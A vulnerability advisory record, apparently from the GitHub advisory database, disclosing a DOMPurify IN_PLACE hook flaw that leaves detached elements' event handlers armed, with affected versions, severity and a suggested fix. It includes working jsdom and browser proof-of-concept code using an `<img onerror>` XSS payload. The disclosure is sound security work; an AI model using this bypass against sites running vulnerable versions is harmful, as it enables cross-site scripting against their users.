@@ -1,0 +1,337 @@
+advisory_id: GHSA-mrv2-3pqr-j5jr
+datasource_id: github_osv/GHSA-mrv2-3pqr-j5jr
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-mrv2-3pqr-j5jr/GHSA-mrv2-3pqr-j5jr.json
+aliases: []
+summary: |
+  DOMPurify IN_PLACE: hook that removes a parent or sibling leaves the detached subtree's event handlers armed (incomplete fix for GHSA-p98j-92pf-mc4p)
+  ### Summary
+
+  The 3.4.16 fix for GHSA-p98j-92pf-mc4p only covers a hook that removes the node it was called for. If an `IN_PLACE` hook removes a different node, like the current node's parent or a sibling that has not been visited yet, that subtree is never walked or neutralized. Event handlers in it stay on the elements, and an `<img onerror>` that was already loading fires after `sanitize()` returns.
+
+  The README says: "Nodes that a hook detaches from the tree ... are treated as removed. In IN_PLACE mode their subtree is neutralized inline, so an `<img onload>` that was already loading when you built the live tree cannot fire after `sanitize()` returns." That does not hold when the detached node is not the hook's own node.
+
+  ### Tested versions
+
+  - 3.4.16 (latest) and main at 18f8f0e
+  - also 3.4.15, 3.4.12 and 2.5.8
+
+  jsdom for the matrix below, and Chromium (Playwright) for the event actually firing.
+
+  ### Details
+
+  `src/purify.ts` line 2134 (`dist/purify.cjs.js` line 2009 in 3.4.16), `_handleHookDetachedNode()`:
+
+  ```js
+  if (currentNode === root || getParentNode(currentNode) !== null) {
+    return false;
+  }
+  if (IN_PLACE) {
+    _neutralizeSubtree(currentNode);
+  }
+  ```
+
+  It only checks whether `currentNode` lost its parent. When a hook removes `currentNode.parentNode` (or any ancestor), `currentNode` still has a parent, so nothing happens. The rest of the removed subtree is no longer reachable by the walker, and it is not in `DOMPurify.removed`, so the post walk pass does not see it either. The same happens when a hook removes a later sibling. This applies to all five element and attribute hooks.
+
+  ### PoC (jsdom)
+
+  ```js
+  const { JSDOM } = require('jsdom')
+  const createDOMPurify = require('dompurify')
+  const win = new JSDOM('<!doctype html><body></body>').window
+  const doc = win.document
+
+  for (const mode of ['self', 'parent', 'nextSibling']) {
+    const DOMPurify = createDOMPurify(win)
+    doc.body.innerHTML = '<div id=root><figure><img class=bad src=a.png>' +
+      '<img id=evil src=x onerror=alert(1)></figure><p>ok</p></div>'
+    const root = doc.getElementById('root')
+    const evil = doc.getElementById('evil')
+
+    // app hook: drop a bad image (self), its wrapper (parent), or the next element (nextSibling)
+    DOMPurify.addHook('afterSanitizeAttributes', (node) => {
+      if (node.getAttribute && node.getAttribute('class') === 'bad') {
+        if (mode === 'self') node.remove()
+        if (mode === 'parent') node.parentNode.remove()
+        if (mode === 'nextSibling') node.nextElementSibling.remove()
+      }
+    })
+
+    DOMPurify.sanitize(root, { IN_PLACE: true })
+    console.log(DOMPurify.version, mode.padEnd(11), 'onerror =', JSON.stringify(evil.getAttribute('onerror')))
+  }
+  ```
+
+  Output on 3.4.16:
+
+  ```
+  3.4.16 self        onerror = null
+  3.4.16 parent      onerror = "alert(1)"
+  3.4.16 nextSibling onerror = "alert(1)"
+  ```
+
+  In `self` mode the walker still reaches the second image and strips `onerror`. In the other two modes the second image is detached with its handler still set. The same result is achieved with each of `beforeSanitizeElements`, `uponSanitizeElement`, `afterSanitizeElements`, `beforeSanitizeAttributes` and `afterSanitizeAttributes`.
+
+  ### PoC (browser)
+
+  The same thing in a real page, served from 127.0.0.1 and opened in Chromium:
+
+  ```html
+  <!doctype html><meta charset=utf-8>
+  <script src="purify.min.js"></script>
+  <body><pre id=log></pre>
+  <script>
+  window.fired = [];
+  function run(mode) {
+    const D = DOMPurify(window);
+    D.addHook('afterSanitizeAttributes', n => {
+      if (n.getAttribute && n.getAttribute('class') === 'bad') {
+        if (mode === 'parent') n.parentNode.remove();
+        if (mode === 'self') n.remove();
+      }
+    });
+    const root = document.createElement('div');
+    document.body.appendChild(root);
+    root.innerHTML = '<figure><img class=bad src=data:,><img src=x onerror="fired.push(\'' + mode + '\')"></figure><p>ok</p>';
+    D.sanitize(root, { IN_PLACE: true });
+    return root.outerHTML;
+  }
+  const a = run('self'), b = run('parent');
+  setTimeout(() => {
+    document.getElementById('log').textContent =
+      'version=' + DOMPurify.version + '\nself out=' + a + '\nparent out=' + b + '\nfired=' + JSON.stringify(fired);
+  }, 1500);
+  </script>
+  ```
+
+  Result on 3.4.16:
+
+  ```
+  version=3.4.16
+  self out=<div><figure><img src="x"></figure><p>ok</p></div>
+  parent out=<div><p>ok</p></div>
+  fired=["parent"]
+  ```
+
+  The returned tree is clean in both cases, but the handler on the detached image runs in the page for `parent`.
+
+  ### Impact
+
+  An app that uses `IN_PLACE` with a hook that removes a wrapper or a nearby element (for example "drop the whole `<figure>` if its image is not allowed") gets DOM XSS from attacker markup after `sanitize()` returns. It needs that kind of hook, so it falls under "input plus an application choice" in SECURITY.md, but it breaks the guarantee the README gives for hook detached nodes and is the same pattern as GHSA-55q2-fjhq-7xh7 and GHSA-p98j-92pf-mc4p.
+
+  ### Suggested fix
+
+  Instead of only checking `currentNode`, check after each hook call whether anything outside the current node was detached. Two simple options:
+
+  - before calling a hook in `IN_PLACE` mode, remember the next node the walker will visit and the current node's ancestors; after the hook, neutralize any of them that are no longer attached under `root`
+  - or, after the walk, neutralize every element that was in the original tree but is no longer connected to `root` (for example by collecting the elements before the walk)
+impacted_packages:
+  - purl: pkg:github/cure53/dompurify
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/cure53/dompurify
+        commit: a77a3e78b59f72fa4d1c83f22e121ad9cc7d3575
+        patch_text:
+    introduced_in_commits: []
+  - purl: pkg:npm/dompurify
+    affected_versions: vers:npm/<=3.4.16
+    fixed_versions: vers:npm/3.4.17
+    affected_packages:
+      - pkg:npm/dompurify@0.4.0
+      - pkg:npm/dompurify@0.4.2
+      - pkg:npm/dompurify@0.4.3
+      - pkg:npm/dompurify@0.4.4
+      - pkg:npm/dompurify@0.4.5
+      - pkg:npm/dompurify@0.6.0
+      - pkg:npm/dompurify@0.6.1
+      - pkg:npm/dompurify@0.6.2
+      - pkg:npm/dompurify@0.6.3
+      - pkg:npm/dompurify@0.6.4
+      - pkg:npm/dompurify@0.6.5
+      - pkg:npm/dompurify@0.6.6
+      - pkg:npm/dompurify@0.6.7
+      - pkg:npm/dompurify@0.7.0
+      - pkg:npm/dompurify@0.7.1
+      - pkg:npm/dompurify@0.7.2
+      - pkg:npm/dompurify@0.7.3
+      - pkg:npm/dompurify@0.7.4
+      - pkg:npm/dompurify@0.8.0
+      - pkg:npm/dompurify@0.8.1
+      - pkg:npm/dompurify@0.8.2
+      - pkg:npm/dompurify@0.8.3
+      - pkg:npm/dompurify@0.8.4
+      - pkg:npm/dompurify@0.8.5
+      - pkg:npm/dompurify@0.8.6
+      - pkg:npm/dompurify@0.8.7
+      - pkg:npm/dompurify@0.8.8
+      - pkg:npm/dompurify@0.8.9
+      - pkg:npm/dompurify@0.9.0
+      - pkg:npm/dompurify@1.0.0
+      - pkg:npm/dompurify@1.0.1
+      - pkg:npm/dompurify@1.0.2
+      - pkg:npm/dompurify@1.0.3
+      - pkg:npm/dompurify@1.0.4
+      - pkg:npm/dompurify@1.0.5
+      - pkg:npm/dompurify@1.0.6
+      - pkg:npm/dompurify@1.0.7
+      - pkg:npm/dompurify@1.0.8
+      - pkg:npm/dompurify@1.0.9
+      - pkg:npm/dompurify@1.0.10
+      - pkg:npm/dompurify@1.0.11
+      - pkg:npm/dompurify@2.0.0
+      - pkg:npm/dompurify@2.0.1
+      - pkg:npm/dompurify@2.0.2
+      - pkg:npm/dompurify@2.0.3
+      - pkg:npm/dompurify@2.0.4
+      - pkg:npm/dompurify@2.0.5
+      - pkg:npm/dompurify@2.0.6
+      - pkg:npm/dompurify@2.0.7
+      - pkg:npm/dompurify@2.0.8
+      - pkg:npm/dompurify@2.0.9
+      - pkg:npm/dompurify@2.0.10
+      - pkg:npm/dompurify@2.0.11
+      - pkg:npm/dompurify@2.0.12
+      - pkg:npm/dompurify@2.0.13
+      - pkg:npm/dompurify@2.0.14
+      - pkg:npm/dompurify@2.0.15
+      - pkg:npm/dompurify@2.0.16
+      - pkg:npm/dompurify@2.0.17
+      - pkg:npm/dompurify@2.1.0
+      - pkg:npm/dompurify@2.1.1
+      - pkg:npm/dompurify@2.2.0
+      - pkg:npm/dompurify@2.2.1
+      - pkg:npm/dompurify@2.2.2
+      - pkg:npm/dompurify@2.2.3
+      - pkg:npm/dompurify@2.2.4
+      - pkg:npm/dompurify@2.2.5
+      - pkg:npm/dompurify@2.2.6
+      - pkg:npm/dompurify@2.2.7
+      - pkg:npm/dompurify@2.2.8
+      - pkg:npm/dompurify@2.2.9
+      - pkg:npm/dompurify@2.3.0
+      - pkg:npm/dompurify@2.3.1
+      - pkg:npm/dompurify@2.3.2
+      - pkg:npm/dompurify@2.3.3
+      - pkg:npm/dompurify@2.3.4
+      - pkg:npm/dompurify@2.3.5
+      - pkg:npm/dompurify@2.3.6
+      - pkg:npm/dompurify@2.3.7
+      - pkg:npm/dompurify@2.3.8
+      - pkg:npm/dompurify@2.3.9
+      - pkg:npm/dompurify@2.3.10
+      - pkg:npm/dompurify@2.3.11
+      - pkg:npm/dompurify@2.3.12
+      - pkg:npm/dompurify@2.4.0
+      - pkg:npm/dompurify@2.4.1
+      - pkg:npm/dompurify@2.4.2
+      - pkg:npm/dompurify@2.4.3
+      - pkg:npm/dompurify@2.4.4
+      - pkg:npm/dompurify@2.4.5
+      - pkg:npm/dompurify@2.4.6
+      - pkg:npm/dompurify@2.4.7
+      - pkg:npm/dompurify@2.4.8
+      - pkg:npm/dompurify@2.4.9
+      - pkg:npm/dompurify@2.5.0
+      - pkg:npm/dompurify@2.5.1
+      - pkg:npm/dompurify@2.5.2
+      - pkg:npm/dompurify@2.5.3
+      - pkg:npm/dompurify@2.5.4
+      - pkg:npm/dompurify@2.5.5
+      - pkg:npm/dompurify@2.5.6
+      - pkg:npm/dompurify@2.5.7
+      - pkg:npm/dompurify@2.5.8
+      - pkg:npm/dompurify@2.5.9
+      - pkg:npm/dompurify@3.0.0
+      - pkg:npm/dompurify@3.0.1
+      - pkg:npm/dompurify@3.0.2
+      - pkg:npm/dompurify@3.0.3
+      - pkg:npm/dompurify@3.0.4
+      - pkg:npm/dompurify@3.0.5
+      - pkg:npm/dompurify@3.0.6
+      - pkg:npm/dompurify@3.0.7
+      - pkg:npm/dompurify@3.0.8
+      - pkg:npm/dompurify@3.0.9
+      - pkg:npm/dompurify@3.0.10
+      - pkg:npm/dompurify@3.0.11
+      - pkg:npm/dompurify@3.1.0
+      - pkg:npm/dompurify@3.1.1
+      - pkg:npm/dompurify@3.1.2
+      - pkg:npm/dompurify@3.1.3
+      - pkg:npm/dompurify@3.1.4
+      - pkg:npm/dompurify@3.1.5
+      - pkg:npm/dompurify@3.1.6
+      - pkg:npm/dompurify@3.1.7
+      - pkg:npm/dompurify@3.2.0
+      - pkg:npm/dompurify@3.2.1
+      - pkg:npm/dompurify@3.2.2
+      - pkg:npm/dompurify@3.2.3
+      - pkg:npm/dompurify@3.2.4
+      - pkg:npm/dompurify@3.2.5
+      - pkg:npm/dompurify@3.2.6
+      - pkg:npm/dompurify@3.2.7
+      - pkg:npm/dompurify@3.3.0
+      - pkg:npm/dompurify@3.3.1
+      - pkg:npm/dompurify@3.3.2
+      - pkg:npm/dompurify@3.3.3
+      - pkg:npm/dompurify@3.4.0
+      - pkg:npm/dompurify@3.4.1
+      - pkg:npm/dompurify@3.4.2
+      - pkg:npm/dompurify@3.4.3
+      - pkg:npm/dompurify@3.4.4
+      - pkg:npm/dompurify@3.4.5
+      - pkg:npm/dompurify@3.4.6
+      - pkg:npm/dompurify@3.4.7
+      - pkg:npm/dompurify@3.4.8
+      - pkg:npm/dompurify@3.4.9
+      - pkg:npm/dompurify@3.4.10
+      - pkg:npm/dompurify@3.4.11
+      - pkg:npm/dompurify@3.4.12
+      - pkg:npm/dompurify@3.4.13
+      - pkg:npm/dompurify@3.4.14
+      - pkg:npm/dompurify@3.4.15
+      - pkg:npm/dompurify@3.4.16
+    fixed_packages:
+      - pkg:npm/dompurify@3.4.17
+    fixed_in_commits: []
+    introduced_in_commits: []
+severities:
+  - score: '2.3'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-mrv2-3pqr-j5jr/GHSA-mrv2-3pqr-j5jr.json
+  - score: LOW
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-693
+  - CWE-79
+references:
+  - url: https://github.com/cure53/DOMPurify
+    reference_type:
+    reference_id:
+  - url: https://github.com/cure53/DOMPurify/commit/a77a3e78b59f72fa4d1c83f22e121ad9cc7d3575
+    reference_type:
+    reference_id:
+  - url: https://github.com/cure53/DOMPurify/pull/1672
+    reference_type:
+    reference_id:
+  - url: https://github.com/cure53/DOMPurify/releases/tag/3.4.17
+    reference_type:
+    reference_id:
+  - url: https://github.com/cure53/DOMPurify/security/advisories/GHSA-mrv2-3pqr-j5jr
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-22 16:24:52+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '2.1'
+  risk_score: '1.1'
